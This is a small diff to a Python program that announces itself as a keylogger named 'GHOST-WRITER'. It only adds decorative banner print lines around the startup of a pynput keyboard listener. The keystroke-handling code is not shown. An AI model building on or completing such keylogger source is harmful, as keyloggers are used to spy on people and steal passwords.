@@ -80,6 +80,12 @@ def on_release(key):
 
 # Start the listener and join the thread
 with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+    print("--------------------------------------------")
+    print("--------------------------------------------")
     print("Welcome to GHOST-WRITER : The Ultimate Keylogger!!")
+    print("--------------------------------------------")
+    print("--------------------------------------------")
+    print("--------------------------------------------")
     print("Keylogger started. Press 'Esc' to stop.")
+    print("--------------------------------------------")
     listener.join()
